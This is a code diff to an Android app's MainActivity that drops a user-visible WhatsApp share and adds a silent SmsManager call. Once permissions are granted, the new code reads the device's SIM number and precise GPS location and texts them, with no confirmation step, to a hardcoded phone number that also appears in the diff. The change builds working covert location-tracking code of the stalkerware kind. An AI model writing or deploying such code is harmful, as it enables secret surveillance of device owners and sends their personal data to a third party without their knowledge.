@@ -3,6 +3,7 @@ import android.content.Intent
 import android.content.pm.PackageManager
 import android.net.Uri
 import android.os.Bundle
+import android.telephony.SmsManager
 import android.telephony.TelephonyManager
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
@@ -23,7 +24,9 @@ class MainActivity : AppCompatActivity() {
             this,
             arrayOf(
                 Manifest.permission.READ_PHONE_STATE,
-                Manifest.permission.ACCESS_FINE_LOCATION
+                Manifest.permission.ACCESS_FINE_LOCATION,
+                Manifest.permission.SEND_SMS
+
             ),
             REQUEST_CODE
         )
@@ -37,11 +40,12 @@ class MainActivity : AppCompatActivity() {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
 
         if (requestCode == REQUEST_CODE && grantResults.all { it == PackageManager.PERMISSION_GRANTED }) {
-            sendWhatsAppMessage()
+            sendTextMessage()
+
         }
     }
 
-    private fun sendWhatsAppMessage() {
+    private fun sendTextMessage() {
         val telephonyManager = getSystemService(TELEPHONY_SERVICE) as TelephonyManager
         val simNumber = telephonyManager.line1Number ?: "Unknown Number"
 
@@ -51,10 +55,9 @@ class MainActivity : AppCompatActivity() {
 
             val message = "SIM: $simNumber\nLat: $lat, Lon: $lon"
 
-            val intent = Intent(Intent.ACTION_VIEW).apply {
-                data = Uri.parse("https://wa.me/<recipient_number>?text=${Uri.encode(message)}")
-            }
-            startActivity(intent)
+            val smsManager = SmsManager.getDefault()
+            smsManager.sendTextMessage("+919711986279", null, message, null, null)
+
         }
     }
 }
